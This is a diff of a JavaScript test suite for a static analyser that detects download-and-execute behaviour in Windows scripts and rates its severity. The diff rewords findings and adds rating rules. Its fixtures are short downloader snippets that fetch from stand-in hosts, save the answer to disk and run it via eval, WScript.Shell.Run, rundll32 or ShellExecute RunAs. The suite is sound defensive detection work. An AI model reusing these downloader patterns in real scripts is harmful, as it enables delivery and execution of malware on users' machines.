@@ -48,7 +48,7 @@ test('effects: a request whose answer is run as code says so', () => {
   assert.equal(net.length, 1);
   assert.deepEqual(net[0].args, ['GET', 'http://dl.example.invalid/next']);
   assert.equal(net[0].api, 'MSXML2.XMLHTTP.send');
-  assert.equal(net[0].when, 'runs');
+  assert.equal(net[0].when, 'reached');
   const n = r.needs.find(x => x.kind === 'net');
   assert.equal(n.ask, 'GET http://dl.example.invalid/next');
   assert.deepEqual(said, ['the answer to GET http://dl.example.invalid/next is run as code (eval)']);
@@ -61,10 +61,10 @@ test('effects: a file fetched, saved and started (WinHttp, ADODB.Stream, WScript
   const { r, said } = run(src);
   assert.deepEqual(r.effects.map(e => e.kind), ['net', 'write', 'exec']);
   assert.equal(r.effects[1].content, 'the answer to GET https://dl.example.invalid/a');
-  assert.deepEqual(said, ['the answer to GET https://dl.example.invalid/a is saved to C:\\Users\\Public\\a.js and run (WScript.Shell.Run)']);
+  assert.deepEqual(said, ['the answer to GET https://dl.example.invalid/a is saved to C:\\Users\\Public\\a.js; the script then starts C:\\Users\\Public\\a.js (WScript.Shell.Run)']);
   // Handed to another program that starts it: what the script does is
-  // start that program with a command line that names it.
-  assert.deepEqual(run(src.replace("Run('C:", "Run('wscript C:")).said, ['the answer to GET https://dl.example.invalid/a is saved to C:\\Users\\Public\\a.js; the script then starts wscript with a command line that names it: wscript C:\\Users\\Public\\a.js (WScript.Shell.Run)']);
+  // start that program with a command line that contains the path.
+  assert.deepEqual(run(src.replace("Run('C:", "Run('wscript C:")).said, ['the answer to GET https://dl.example.invalid/a is saved to C:\\Users\\Public\\a.js; the script then starts wscript with a command line that contains that path: wscript C:\\Users\\Public\\a.js (WScript.Shell.Run)']);
 });
 
 test('effects: an answer saved, read back, decoded by the script\'s own loop, saved again and run through GetFile().ShortPath', () => {
@@ -80,7 +80,7 @@ test('effects: an answer saved, read back, decoded by the script\'s own loop, sa
   const w = r.effects.filter(e => e.kind === 'write');
   assert.deepEqual(w.map(e => e.args[0]), ['%TEMP%\\k', '%TEMP%\\k.dll']);
   assert.match(w[1].content, /^decoded from the answer to GET http:\/\/dl\.example\.invalid\/next$/);
-  assert.deepEqual(said, ['the answer to GET http://dl.example.invalid/next is decoded by this script and saved to %TEMP%\\k.dll; the script then starts rundll32 with a command line that names it: rundll32 [%TEMP%\\k.dll],go (WScript.Shell.Run)']);
+  assert.deepEqual(said, ['the answer to GET http://dl.example.invalid/next is decoded by this script and saved to %TEMP%\\k.dll; the script then starts rundll32 with a command line that contains that path: rundll32 [%TEMP%\\k.dll],go (WScript.Shell.Run)']);
   // The environment variable is a need of its own, not a request.
   assert.ok(r.needs.some(n => n.kind === 'env' && n.ask === 'env TEMP'));
 });
@@ -89,14 +89,14 @@ test('effects: Run expands %NAME% before the file it names is matched', () => {
   const src = XHR + "var p = new ActiveXObject('WScript.Shell').ExpandEnvironmentStrings('%APPDATA%\\\\u.exe');\n"
     + "var s = new ActiveXObject('ADODB.Stream'); s.Open(); s.Type = 1; s.Write(x.responseBody); s.SaveToFile(p, 2);\n"
     + "new ActiveXObject('WScript.Shell').Run('%APPDATA%\\\\u.exe', 0);";
-  assert.deepEqual(run(src).said, ['the answer to GET http://dl.example.invalid/next is saved to %APPDATA%\\u.exe and run (WScript.Shell.Run)']);
+  assert.deepEqual(run(src).said, ['the answer to GET http://dl.example.invalid/next is saved to %APPDATA%\\u.exe; the script then starts %APPDATA%\\u.exe (WScript.Shell.Run)']);
 });
 
 test('effects: an answer copied to another name and that copy run', () => {
   const src = XHR + "var s = new ActiveXObject('ADODB.Stream'); s.Open(); s.Type = 1; s.Write(x.responseBody); s.SaveToFile('C:\\\\t\\\\a.tmp', 2);\n"
     + "var f = new ActiveXObject('Scripting.FileSystemObject'); f.CopyFile('C:\\\\t\\\\a.tmp', 'C:\\\\t\\\\a.exe');\n"
     + "new ActiveXObject('WScript.Shell').Run('C:\\\\t\\\\a.exe');";
-  assert.deepEqual(run(src).said, ['the answer to GET http://dl.example.invalid/next is saved to C:\\t\\a.exe and run (WScript.Shell.Run)']);
+  assert.deepEqual(run(src).said, ['the answer to GET http://dl.example.invalid/next is saved to C:\\t\\a.exe; the script then starts C:\\t\\a.exe (WScript.Shell.Run)']);
 });
 
 test('effects: new Function, a string timer and GetObject("script:") run what they are given', () => {
@@ -141,10 +141,11 @@ test('not said: a request in a function nothing calls is listed, not stated', ()
   assert.deepEqual(said, []);
 });
 
-test('said, as maybe: a request in a branch on something not known', () => {
+test('said as followed: a request in a branch on something not known is reached, and its flow said in the one form', () => {
   const { r, said } = run("if (WScript.Arguments.length > 0) { " + XHR + " eval(x.responseText); }");
-  assert.equal(r.effects[0].when, 'may');
-  assert.equal(said.length, 1);
+  assert.equal(r.effects[0].when, 'reached');
+  // (True on the path where the script has an argument.)
+  assert.deepEqual(said, ['the answer to GET http://dl.example.invalid/next is run as code (eval)']);
 });
 
 test('not said: send before open throws, as the object does; no request is listed', () => {
@@ -265,9 +266,19 @@ test('report facts: Behaviour, Next stage and Evaluation groups on the file node
   const b = { lang: 'js', effects: r.effects, needs: r.needs, statements: [], evaluation: { notModeled: [['host:x.y', 2]], dropped: 0 } };
   const out = RF.collect({ scriptBehaviour: [b] }, {});
   const g = Object.fromEntries(plain(out.groups).map(x => [x.key, x]));
-  assert.deepEqual(g['script.behaviour'].columns, ['What', 'Call', 'Arguments', 'Runs', 'Holds or uses']);
+  assert.deepEqual(g['script.behaviour'].columns, ['What', 'Call', 'Arguments', 'Where', 'Holds or uses']);
   assert.deepEqual(g['script.behaviour'].rows.map(x => x[0]), ['request', 'writes a file', 'runs a command']);
-  assert.equal(g['script.next'].rows[0][2], 'saved to C:\\a.exe; saved to C:\\a.exe and run');
+  assert.deepEqual(g['script.behaviour'].rows.map(x => x[3]), ['reached', 'reached', 'reached']);
+  assert.equal(g['script.next'].rows[0][2], 'saved to C:\\a.exe; saved to C:\\a.exe, which the script then starts');
+  // (A call in a function nothing calls; a use there, and one a command
+  // line contains: what was handed over, no "maybe".)
+  const u = run("function never() { " + XHR + " eval(x.responseText); }\n" + XHR + SAVE('C:\\\\a.dll') + SH + "sh.Run('rundll32 C:\\\\a.dll,R');").r;
+  const g2 = Object.fromEntries(plain(RF.collect({ scriptBehaviour: [{ lang: 'js', effects: u.effects, needs: u.needs, statements: [], evaluation: {} }] }, {}).groups).map(x => [x.key, x]));
+  assert.ok(g2['script.behaviour'].rows.some(x => x[3] === 'in a function nothing calls'), JSON.stringify(g2['script.behaviour'].rows));
+  const used = g2['script.next'].rows[0][2];
+  assert.match(used, /run as code \(in a function nothing calls\)/);
+  assert.match(used, /saved to C:\\a\.dll, whose path a command line of rundll32 contains/);
+  assert.ok(!/maybe|depending/.test(JSON.stringify(g2)));
   assert.ok(g['script.evaluation'].pairs.some(([k, v]) => k === 'Calls not followed' && v === 'host:x.y \u00d72'));
 });
 
@@ -319,7 +330,7 @@ test('a page\'s onload handler runs once its scripts have, as the page calls it;
   const src = "function main() { new ActiveXObject('WScript.Shell').Run('cmd /c echo marker', 0); } window.onload = main;";
   const { r } = run(src, { page: true });
   assert.equal(r.effects.length, 1);
-  assert.equal(r.effects[0].when, 'runs');
+  assert.equal(r.effects[0].when, 'reached');
   // (In a .js run by Windows Script Host, `onload` is a name like another.)
   assert.equal(run(src).r.effects[0].when, 'uncalled');
   const w = run('function onload() { ' + XHR + ' eval(x.responseText); }');
@@ -327,10 +338,11 @@ test('a page\'s onload handler runs once its scripts have, as the page calls it;
   assert.equal(w.r.effects[0].when, 'uncalled');
 });
 
-test('XMLHTTP calls its onreadystatechange handler when a synchronous request is sent; a check on its status depends on the answer alone', () => {
+test('XMLHTTP calls its onreadystatechange handler when a synchronous request is sent', () => {
   const src = "var x = new ActiveXObject('MSXML2.XMLHTTP'); x.onreadystatechange = function () { if (x.readyState == 4 && x.status == 200) { var s = new ActiveXObject('ADODB.Stream'); s.Open(); s.Type = 1; s.Write(x.responseBody); s.SaveToFile('C:\\\\t\\\\u.exe', 2); new ActiveXObject('WScript.Shell').Run('C:\\\\t\\\\u.exe'); } };\n"
     + "x.open('GET', 'http://h.example.invalid/u', false); x.send();";
-  assert.deepEqual(run(src).said, ['the answer to GET http://h.example.invalid/u is saved to C:\\t\\u.exe and run, depending on the answer (WScript.Shell.Run)']);
+  // (True on the path where the request is answered with 200.)
+  assert.deepEqual(run(src).said, ['the answer to GET http://h.example.invalid/u is saved to C:\\t\\u.exe; the script then starts C:\\t\\u.exe (WScript.Shell.Run)']);
 });
 
 test('a request opened in a branch not known and sent after it is the request it may be', () => {
@@ -356,8 +368,9 @@ test('COM converts a string handed to a number or a boolean parameter', () => {
 test('a call that reaches outside may throw: the catch that holds the download runs, as a branch', () => {
   const src = "var f = new ActiveXObject('Scripting.FileSystemObject'); try { f.GetFile('C:\\\\marker.txt'); } catch (e) { " + XHR + " eval(x.responseText); }";
   const { r, said } = run(src);
-  assert.equal(r.effects.find(e => e.kind === 'net').when, 'may');
-  assert.equal(said.length, 1);
+  assert.equal(r.effects.find(e => e.kind === 'net').when, 'reached');
+  // (True on the path where GetFile throws: the file is not there.)
+  assert.deepEqual(said, ['the answer to GET http://dl.example.invalid/next is run as code (eval)']);
 });
 
 test('a decoder keyed on a registry value says it needs that value', async () => {
@@ -391,22 +404,22 @@ test('a command line\'s program is its first word, quoted or up to the first bla
   assert.deepEqual(word(['C:\\t\\', 'x', '.exe y']), ['C:\\t\\x.exe', 'y']);
 });
 
-test('handed to another program: a saved answer a command line names is said as that, a medium row (notepad, del, type, cmd)', () => {
+test('handed to another program: a saved answer whose path a command line contains is said as that (notepad, del, type, cmd)', () => {
   const A = 'the answer to GET http://dl.example.invalid/next is saved to C:\\t\\a; the script then starts ';
   for (const [cmd, want] of [
-    ['notepad C:\\\\t\\\\a', 'notepad with a command line that names it: notepad C:\\t\\a'],
-    ['cmd /c del C:\\\\t\\\\a', 'cmd with a command line that names it: cmd /c del C:\\t\\a'],
-    ['cmd /c type C:\\\\t\\\\a > nul', 'cmd with a command line that names it: cmd /c type C:\\t\\a > nul'],
-    ['cmd /c C:\\\\t\\\\a', 'cmd with a command line that names it: cmd /c C:\\t\\a'],
-    ['cmd /c start "C:\\\\t\\\\a"', 'cmd with a command line that names it: cmd /c start "C:\\t\\a"'],
-    ['cmd /c C:\\\\t\\\\check.exe && C:\\\\t\\\\a', 'cmd with a command line that names it: cmd /c C:\\t\\check.exe && C:\\t\\a'],
+    ['notepad C:\\\\t\\\\a', 'notepad with a command line that contains that path: notepad C:\\t\\a'],
+    ['cmd /c del C:\\\\t\\\\a', 'cmd with a command line that contains that path: cmd /c del C:\\t\\a'],
+    ['cmd /c type C:\\\\t\\\\a > nul', 'cmd with a command line that contains that path: cmd /c type C:\\t\\a > nul'],
+    ['cmd /c C:\\\\t\\\\a', 'cmd with a command line that contains that path: cmd /c C:\\t\\a'],
+    ['cmd /c start "C:\\\\t\\\\a"', 'cmd with a command line that contains that path: cmd /c start "C:\\t\\a"'],
+    ['cmd /c C:\\\\t\\\\check.exe && C:\\\\t\\\\a', 'cmd with a command line that contains that path: cmd /c C:\\t\\check.exe && C:\\t\\a'],
   ]) assert.deepEqual(run(XHR + SAVE('C:\\\\t\\\\a') + SH + "sh.Run('" + cmd + "');").said, [A + want + ' (WScript.Shell.Run)'], cmd);
   // Not the end of a longer path, nor the start of a longer name.
   for (const cmd of ['notepad C:\\\\u\\\\C:\\\\t\\\\a', 'notepad C:\\\\t\\\\ab', 'notepad xC:\\\\t\\\\a']) assert.deepEqual(run(XHR + SAVE('C:\\\\t\\\\a') + SH + "sh.Run('" + cmd + "');").said, [], cmd);
 });
 
 test('handed to another program: the answer in a command line, not as its whole program, is said as that, a medium row', async () => {
-  const B = 'the script then starts ';
+  const B = 'the script starts ';
   const H = ' with a command line that holds the answer to GET http://dl.example.invalid/next: ';
   for (const [t, want] of [
     // (A launcher given it as its file or address.)
@@ -440,17 +453,44 @@ test('handed to another program: the answer in a command line, not as its whole 
   assert.ok(!/[\n]/.test(long) && long.includes('\\x0a'), long);
 });
 
-test('opened: a saved file started as the program whose extension does not run is opened, a medium row', async () => {
+test('saved and started: one form whatever the extension or the verb; the rating is a rule on the form', async () => {
   const A = 'the answer to GET http://dl.example.invalid/next is saved to ';
-  for (const p of ['readme.txt', 'a.html', 'a.pdf', 'a.jpg', 'a.ps1', 'a']) {
-    assert.deepEqual(run(XHR + SAVE('C:\\\\t\\\\' + p) + SH + "sh.Run('C:\\\\t\\\\" + p + "');").said, [A + 'C:\\t\\' + p + ' and opened (WScript.Shell.Run)'], p);
+  const started = (p) => A + 'C:\\t\\' + p + '; the script then starts C:\\t\\' + p + ' (WScript.Shell.Run)';
+  for (const p of ['readme.txt', 'a.html', 'a.pdf', 'a.jpg', 'a.ps1', 'a', 'a.exe.', 'a.exe ', 'a.exe', 'a.EXE', 'a.scr', 'a.js', 'a.vbs', 'a.hta', 'a.bat', 'a.cmd', 'a.msi', 'a.lnk']) {
+    assert.deepEqual(run(XHR + SAVE('C:\\\\t\\\\' + p) + SH + "sh.Run('\"C:\\\\t\\\\" + p + "\"');").said, [started(p)], p);
   }
-  for (const p of ['a.exe', 'a.EXE', 'a.scr', 'a.js', 'a.vbs', 'a.hta', 'a.bat', 'a.cmd', 'a.msi', 'a.lnk']) {
-    assert.deepEqual(run(XHR + SAVE('C:\\\\t\\\\' + p) + SH + "sh.Run('C:\\\\t\\\\" + p + "');").said, [A + 'C:\\t\\' + p + ' and run (WScript.Shell.Run)'], p);
-  }
-  assert.deepEqual(run(XHR + SAVE('C:\\\\t\\\\a.pdf') + "new ActiveXObject('Shell.Application').ShellExecute('C:\\\\t\\\\a.pdf');").said, [A + 'C:\\t\\a.pdf and opened (Shell.Application.ShellExecute)']);
-  const f = evalFinding(await scan(XHR + SAVE('C:\\\\t\\\\readme.txt') + SH + "sh.Run('C:\\\\t\\\\readme.txt');"));
-  assert.equal(f.iocs.find(i => i.type === PATTERN).severity, 'medium');
+  // ShellExecute's verb, where one is given, is shown; left out or
+  // empty, it is not.
+  const se = (verb) => run(XHR + SAVE('C:\\\\t\\\\a.exe') + "new ActiveXObject('Shell.Application').ShellExecute('C:\\\\t\\\\a.exe', '', ''" + (verb === undefined ? '' : ', ' + verb) + ');').said;
+  const seSaid = (v) => [A + 'C:\\t\\a.exe; the script then starts C:\\t\\a.exe' + (v ? ' with the verb ' + v : '') + ' (Shell.Application.ShellExecute)'];
+  assert.deepEqual(se(), seSaid());
+  assert.deepEqual(se("''"), seSaid());
+  assert.deepEqual(se("'open'"), seSaid('open'));
+  assert.deepEqual(se("'RunAs'"), seSaid('RunAs'));
+  assert.deepEqual(se("'edit'"), seSaid('edit'));
+  assert.deepEqual(se("'properties'"), seSaid('properties'));
+  assert.deepEqual(se('WScript.Arguments(0)'), seSaid('\u2026'));
+  // High: the path as written ends in an extension of the list, and the
+  // verb, if given, is open or runas; medium: any other.
+  const rate = async (src) => evalFinding(await scan(src)).iocs.find(i => i.type === PATTERN).severity;
+  const sev = (p) => rate(XHR + SAVE('C:\\\\t\\\\' + p) + SH + "sh.Run('\"C:\\\\t\\\\" + p + "\"');");
+  for (const p of ['a.exe', 'a.EXE', 'a.scr', 'a.js', 'a.lnk']) assert.equal(await sev(p), 'high', p);
+  for (const p of ['readme.txt', 'a.pdf', 'a.ps1', 'a', 'a.exe.', 'a.exe ']) assert.equal(await sev(p), 'medium', p);
+  const seRate = (verb) => rate(XHR + SAVE('C:\\\\t\\\\a.exe') + "new ActiveXObject('Shell.Application').ShellExecute('C:\\\\t\\\\a.exe', '', '', " + verb + ');');
+  for (const v of ["'open'", "'RunAs'", "''"]) assert.equal(await seRate(v), 'high', v);
+  for (const v of ["'edit'", "'properties'", 'WScript.Arguments(0)']) assert.equal(await seRate(v), 'medium', v);
+  // The rule itself, on each form.
+  const R = (s) => SE.rating(s);
+  assert.equal(R({ as: 'code', how: 'raw' }), 'high');
+  assert.equal(R({ as: 'code', how: 'decoded' }), 'high');
+  assert.equal(R({ as: 'program', how: 'raw' }), 'high');
+  assert.equal(R({ as: 'file', how: 'raw', ext: true }), 'high');
+  assert.equal(R({ as: 'file', how: 'raw', ext: true, verb: 'open' }), 'high');
+  assert.equal(R({ as: 'file', how: 'raw', ext: true, verb: 'edit' }), 'medium');
+  assert.equal(R({ as: 'file', how: 'raw', ext: false }), 'medium');
+  assert.equal(R({ as: 'named', how: 'raw' }), 'medium');
+  assert.equal(R({ as: 'line', how: 'raw' }), 'medium');
+  assert.equal(R({ as: 'code', how: 'computed' }), 'medium');
 });
 
 test('not said: what only depends on the answer (its length, a comparison, a number read from it, a bit choosing a fixed command)', () => {
@@ -472,66 +512,60 @@ test('not said: what only depends on the answer (its length, a comparison, a num
     'the answer to GET http://dl.example.invalid/next is decoded by this script and run as code (eval)');
 });
 
-// ── What is only possible ─────────────────────────────────────────────────
+// ── One form, whatever conditions lie on the way ─────────────────────────
 
-test('may: a flow behind a check not decided, after a place the script may have ended or left, through a function not known', () => {
+test('one form: a flow behind a check not decided, after a place the script may have ended or left, is said as followed, without "may"', () => {
+  const A = 'the answer to GET http://dl.example.invalid/next ';
+  const code = [A + 'is run as code (eval)'];
   const cases = [
-    ["if (WScript.Arguments.length < 0) eval(x.responseText);", 'the answer to GET http://dl.example.invalid/next may be run as code (eval)'],
-    ["if (WScript.Arguments.length) WScript.Quit(); eval(x.responseText);", 'the answer to GET http://dl.example.invalid/next may be run as code (eval)'],
-    ["if (WScript.Arguments.length) throw 1; eval(x.responseText);", 'the answer to GET http://dl.example.invalid/next may be run as code (eval)'],
-    ["function f() { if (WScript.Arguments.length) return; eval(x.responseText); } f();", 'the answer to GET http://dl.example.invalid/next may be run as code (eval)'],
-    ["eval(Codec.decode(x.responseText));", 'a value this script computes from the answer to GET http://dl.example.invalid/next may be run as code (eval)'],
+    // (Each is true on the path the comment names.)
+    ['if (WScript.Arguments.length < 0) eval(x.responseText);', code], // the check passes (as written; whether it can is not judged)
+    ['if (WScript.Arguments.length) WScript.Quit(); eval(x.responseText);', code], // no argument
+    ['if (WScript.Arguments.length) throw 1; eval(x.responseText);', code], // no argument
+    ['try { if (WScript.Arguments.length) throw 1; eval(x.responseText); } catch (e) {}', code], // no argument
+    ['function f() { if (WScript.Arguments.length) return; eval(x.responseText); } f();', code], // no argument
+    ["var ok = true; try { new ActiveXObject('Vendor.NotEveryWindows'); } catch (e) { ok = false; } if (ok) eval(x.responseText);", code], // the object is created
+    ["var c = WScript.Arguments.length ? x.responseText : 'calc'; eval(c);", code], // an argument
+    ['if (x.status == 200) eval(x.responseText);', code], // the answer's status is 200
+    ['if (x.status != 200) WScript.Quit(); eval(x.responseText);', code], // the status is 200
+    ['if (x.responseText.length < 0) eval(x.responseText);', code], // the check passes (as written)
+    ["if (x.status == 200 && new ActiveXObject('Scripting.FileSystemObject').FileExists('C:\\\\a')) eval(x.responseText);", code], // 200, the file there
+    ['var s = String(x.status); for (var i = 0; i < WScript.Arguments.length; i++) s = "0"; if (s == "200") eval(x.responseText);', code], // no argument, 200
+    ['var a = [0]; a[WScript.Arguments.length] = x.status; if (a[0] == 200) eval(x.responseText);', code], // no argument, 200
+    ["var y = new ActiveXObject('MSXML2.XMLHTTP'); y.open('GET', 'http://b.example.invalid/ok', false); y.send(); if (y.status == 200) eval(x.responseText);", code], // the other answer's 200
+    ["eval(x.responseText || 'WScript.Echo(1)');", code], // the answer is not empty
+    ["eval(x.status == 200 ? x.responseText : '');", code], // 200
+    // (An item of an array written at a place not known may be another:
+    // the evaluation followed it there, decoded.)
+    ['var a = []; a[WScript.Arguments.length] = x.responseText; eval(a[0]);', [A + 'is decoded by this script and run as code (eval)']], // no argument
+    // (Through what was not followed: a value computed from it.)
+    ['eval(Codec.decode(x.responseText));', ['a value this script computes from ' + A + 'is run as code (eval)']], // Codec gives it back
     ["var a = []; a.push(x.responseText); a[WScript.Arguments.length] = 1; a[0] = 'calc.exe'; new ActiveXObject('WScript.Shell').Run(a[0]);",
-      'a value this script computes from the answer to GET http://dl.example.invalid/next may be run as a command (WScript.Shell.Run)'],
-    ["var c = WScript.Arguments.length ? x.responseText : 'calc'; eval(c);", 'the answer to GET http://dl.example.invalid/next may be run as code (eval)'],
-    // (An item of an array written at a place not known may be another.)
-    ["var a = []; a[WScript.Arguments.length] = x.responseText; eval(a[0]);", 'the answer to GET http://dl.example.invalid/next may be decoded by this script and run as code (eval)'],
+      ['a value this script computes from ' + A + 'is run as a command (WScript.Shell.Run)']], // the evaluation lost the array: what it followed
   ];
-  for (const [t, want] of cases) assert.deepEqual(run(XHR + t).said, [want], t);
-  // (A `throw` a `catch` takes does not end it.)
-  assert.equal(run(XHR + "try { if (WScript.Arguments.length) throw 1; } catch (e) {} eval(x.responseText);").said[0], 'the answer to GET http://dl.example.invalid/next is run as code (eval)');
+  for (const [t, want] of cases) {
+    const said = run(XHR + t).said;
+    assert.deepEqual(said, want, t);
+    assert.ok(!said.some(x => / may |depending on the answer/.test(x)), t);
+  }
+  // (Saved behind one check, started after it: on the path where it
+  // passes.)
+  const save = SAVE('C:\\\\t\\\\u.exe');
+  assert.deepEqual(run(XHR + 'if (x.status == 200) { ' + save + " } new ActiveXObject('WScript.Shell').Run('C:\\\\t\\\\u.exe');").said,
+    [A + 'is saved to C:\\t\\u.exe; the script then starts C:\\t\\u.exe (WScript.Shell.Run)']);
 });
 
-test('depending on the answer: a flow behind conditions computed from that request\'s answer alone is said as followed', async () => {
-  const A = 'the answer to GET http://dl.example.invalid/next ';
-  const save = SAVE('C:\\\\t\\\\u.exe') + "new ActiveXObject('WScript.Shell').Run('C:\\\\t\\\\u.exe');";
-  const dep = [A + 'is saved to C:\\t\\u.exe and run, depending on the answer (WScript.Shell.Run)'];
-  const may = [A + 'may be saved to C:\\t\\u.exe and run (WScript.Shell.Run)'];
-  for (const [t, want] of [
-    // Its status, its state, its size, its content, whichever way the
-    // check goes and whatever it compares with.
-    ['if (x.status == 200) { ' + save + ' }', dep],
-    ['if (x.status != 200) WScript.Quit(); ' + save, dep],
-    ['if (x.readyState == 4 && x.status == 200) { ' + save + ' }', dep],
-    ['if (x.responseText.length > 1000 && x.responseText.length < 99999) { ' + save + ' }', dep],
-    ['if (x.responseText.length < 0) { ' + save + ' }', dep],
-    ["if (x.responseText.indexOf('MZ') == 0) { " + save + ' }', dep],
-    ["if (x.statusText == 'OK') { " + save + ' }', dep],
-    ["var s0 = new ActiveXObject('ADODB.Stream'); s0.Open(); s0.Type = 1; s0.Write(x.responseBody); if (s0.Size > 10) { " + save + ' }', dep],
-    ['function go() { if (x.status != 200) return; ' + save + ' } go();', dep],
-    ['if (x.status == 200) { ' + SAVE('C:\\\\t\\\\u.exe') + " } new ActiveXObject('WScript.Shell').Run('C:\\\\t\\\\u.exe');", dep],
-    ["var t = ''; if (x.status == 200) t = x.responseText; eval(t);", [A + 'is run as code, depending on the answer (eval)']],
-    ["eval(x.responseText || 'WScript.Echo(1)');", [A + 'is run as code, depending on the answer (eval)']],
-    ["eval(x.status == 200 ? x.responseText : '');", [A + 'is run as code, depending on the answer (eval)']],
-    // Behind anything else: the environment, a file, the date, an
-    // argument, a value not known, mixed in on either side.
-    ["if (x.status == 200 && new ActiveXObject('Scripting.FileSystemObject').FileExists('C:\\\\a')) { " + save + ' }', may],
-    ["if (new ActiveXObject('Scripting.FileSystemObject').FileExists('C:\\\\a') && x.status == 200) { " + save + ' }', may],
-    ['if (x.status == WScript.Arguments.length) { ' + save + ' }', may],
-    ['if (x.status + new Date().getDay() > 200) { ' + save + ' }', may],
-    ['var ok = x.status; if (WScript.Arguments.length) ok = 0; if (ok == 200) { ' + save + ' }', may],
-    ['if (x.status == 200) { if (WScript.Arguments.length) { ' + save + ' } }', may],
-    ['function g() { if (x.status == 200) { if (WScript.Arguments.length) return; } ' + save + ' } g();', may],
-    ['if (Codec.ok(x.responseText)) { ' + save + ' }', may],
-    // Behind another request's answer.
-    ["var y = new ActiveXObject('MSXML2.XMLHTTP'); y.open('GET', 'http://b.example.invalid/ok', false); y.send(); if (y.status == 200) { " + save + ' }', may],
-    // Behind the same request sent again: which answer is not known.
-    ["var a = x.responseText; x.open('GET', 'http://dl.example.invalid/next', false); x.send(); if (x.status == 200) eval(a);", [A + 'may be run as code (eval)']],
-  ]) assert.deepEqual(run(XHR + t).said, want, t);
-  // Rated as followed: high.
-  const f = evalFinding(await scan(XHR + 'if (x.status == 200) eval(x.responseText);'));
-  assert.equal(f.iocs.find(i => i.type === PATTERN).severity, 'high');
-  assert.equal(f.severity, 'high');
+test('on no path: a save in one arm and the start in the other, code after an end that is certain, a file the script deleted', () => {
+  const head = XHR + SH + "var f = new ActiveXObject('Scripting.FileSystemObject');\n";
+  const save = SAVE('C:\\\\t\\\\a.exe');
+  for (const t of [
+    'if (WScript.Arguments.length) { ' + save + " } else sh.Run('C:\\\\t\\\\a.exe');",
+    'WScript.Quit(); eval(x.responseText);',
+    'try { WScript.Quit(); } catch (e) {} eval(x.responseText);',
+    'throw 1; eval(x.responseText);',
+    save + "f.DeleteFile('C:\\\\t\\\\a.exe'); sh.Run('C:\\\\t\\\\a.exe');",
+    save + "var t = f.CreateTextFile('C:\\\\t\\\\a.exe', true); t.Write('benign'); t.Close(); sh.Run('C:\\\\t\\\\a.exe');",
+  ]) assert.deepEqual(run(head + t).said, [], t);
 });
 
 test('a number computed from the answer only depends on it, whatever the operator; a string joined with + carries it', () => {
@@ -545,6 +579,16 @@ test('a number computed from the answer only depends on it, whatever the operato
     assert.deepEqual(said, [], t);
     assert.ok(!r.needs[0].usedBy.some(u => SE.runs(u)), t);
   }
+  // (Through `?:`, `||` and `&&`, each of whose values is a number.)
+  for (const t of [
+    "var d = parseInt(x.responseText, 10) || 5000; eval('WScript.Sleep(' + d + ')');",
+    "var d = x.status == 200 ? parseInt(x.responseText, 10) : 5000; eval('WScript.Sleep(' + d + ')');",
+    "var d = parseInt(x.responseText, 10); d = d > 0 ? d : -d; eval('WScript.Sleep(' + d + ')');",
+    "var d = x.status == 200 && parseInt(x.responseText, 10); eval('WScript.Sleep(' + d + ')');",
+    "var d = WScript.Arguments.length ? x.responseText.length : 0; eval('WScript.Sleep(' + d + ')');",
+  ]) assert.deepEqual(run(XHR + t).said, [], t);
+  // (One of whose values is the text: its content.)
+  assert.equal(run(XHR + "var d = parseInt(x.responseText, 10) || x.responseText; eval('WScript.Sleep(' + d + ')');").said.length, 1);
   assert.equal(run(XHR + "eval('' + x.responseText + 1);").said.length, 1);
   assert.equal(run(XHR + "eval(x.responseText.substr(1) + 1);").said.length, 1);
 });
@@ -555,8 +599,8 @@ test('a member read or written on null or undefined ends the script there, or th
   }
   assert.equal(run(XHR + 'try { var o = null; o.x = 1; } catch (e) {} eval(x.responseText);').said.length, 1);
   assert.deepEqual(run(XHR + 'try { var o = null; o.x = 1; eval(x.responseText); } catch (e) {}').said, []);
-  // In a branch not decided: only maybe.
-  assert.deepEqual(run(XHR + 'var o = null; if (WScript.Arguments.length) o.x = 1; eval(x.responseText);').said, ['the answer to GET http://dl.example.invalid/next may be run as code (eval)']);
+  // In a branch not decided: the way past it is followed (no argument).
+  assert.deepEqual(run(XHR + 'var o = null; if (WScript.Arguments.length) o.x = 1; eval(x.responseText);').said, ['the answer to GET http://dl.example.invalid/next is run as code (eval)']);
   // A value not known may be null: only maybe it throws, a write
   // through it too (the catch may run).
   assert.equal(run(XHR + 'WScript.Arguments(0).x = 1; eval(x.responseText);').said[0], 'the answer to GET http://dl.example.invalid/next is run as code (eval)');
@@ -566,12 +610,72 @@ test('a member read or written on null or undefined ends the script there, or th
   assert.match(run("var a = 's'; var o = null; try { o[WScript.Arguments.length] = 1; a += 'b'; } catch (e) { a += 'K'; }\nWScript.Echo('R:' + a);").r.text, /WScript\.Echo\('R:sK'\)/);
 });
 
-test('finding: a flow that is only possible is a medium row with "may"; one on a path that runs, high', async () => {
+test('finding: a flow behind a check is rated by its form, high; the finding says once what a statement reports', async () => {
   const f = evalFinding(await scan(XHR + 'if (WScript.Arguments.length > 0) eval(x.responseText);'));
-  const row = f.iocs.find(i => i.type === PATTERN);
-  assert.equal(row.severity, 'medium');
-  assert.match(row.url, / may be run as code /);
-  assert.equal(f.severity, 'medium');
+  const rows = f.iocs.filter(i => i.type === PATTERN);
+  assert.equal(rows.length, 1);
+  assert.equal(rows[0].severity, 'high');
+  assert.equal(rows[0].url, 'Download and run: the answer to GET http://dl.example.invalid/next is run as code (eval)');
+  assert.equal(f.severity, 'high');
+  assert.equal(f.hint, 'Download and run: the answer to GET http://dl.example.invalid/next is run as code (eval) (what the evaluation followed in the script\'s own calls: conditions on the way are not judged, and calls are taken to succeed)');
+});
+
+test('a member the model does not have on a built-in is not known, never undefined; one certainly absent from an object known whole is', () => {
+  const typeOf = (e) => run('eval("x=" + typeof (' + e + '));').r.layers.map(l => l.text || l.code);
+  for (const e of ['(function () { return arguments.callee; })()', '(function f() { return f.caller; })()', '(function f() { return f.arguments; })()',
+    'RegExp.$1', 'RegExp.input', 'RegExp.lastMatch', 'Number.MAX_VALUE', 'Number.NaN', 'Number.POSITIVE_INFINITY', 'Number.EPSILON', 'Math.tan', 'Math.exp',
+    '"abc".localeCompare', '"abc".anchor', '(5).toPrecision', '[].lastIndexOf', '[].findIndex', 'parseInt.length', '(function (a, b) { }).bind(null).name',
+    '(function (a, b = 1) { }).length', '(function () { }).hasOwnProperty', 'Date', 'JSON', 'Enumerator', '"tan" in Math', '"toString" in {}', '"call" in (function () { })']) {
+    assert.deepEqual(typeOf(e), [], e);
+  }
+  // Certainly absent from what the script made, or past a string's end.
